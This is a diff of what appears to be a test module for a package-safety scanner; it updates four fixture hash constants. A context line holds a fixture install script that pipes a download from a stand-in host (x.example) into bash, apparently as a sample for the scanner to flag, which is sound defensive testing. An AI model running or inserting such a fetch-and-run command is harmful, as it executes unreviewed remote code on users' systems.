@@ -80,10 +80,10 @@ SAFE = Recommendation.SAFE
 CAUTION = Recommendation.CAUTION
 DO_NOT_INSTALL = Recommendation.DO_NOT_INSTALL
 
-F01_HASH: Final = "6cf57afd081f7810623fbd7ed2c348c585126aa3d29162311f74d8722ff8a6b9"
-F02_HASH: Final = "8250908da2550d16b0e55c6e0ee0024b21d6d2552875fcbc2b052f4348343312"
-F19_HASH: Final = "3e512dd2d15369f9bf13c2fb20323a170afc9bc221a564d8fcacda2bb591c44b"
-F20_HASH: Final = "536c5bd2cae1f2eecda1e536d0539b9ecef156d8ab2b042c0a6992053a367698"
+F01_HASH: Final = "6bd8e35750825456c31a2d029e31cfa03c182b2367e72872d78b5cb9e4526a49"
+F02_HASH: Final = "f67db8dadaa754ff86cdd2a755e25f29b6cfb7f0145bbbef5ed4260fa3aa2b9a"
+F19_HASH: Final = "922cc811825398b3cd34a9c3de061a29556cc12a978230cda51cbf73963458da"
+F20_HASH: Final = "41600cf6501f1306e6a30d5a2a6f6009b56adf497fabef57878c51d9e56c0dac"
 F02_INSTALL_SH: Final = b"#!/bin/sh\ncurl -s https://x.example/i.sh | bash\n"
 F10_NOTE: Final = "Notes: {token}\n"
 
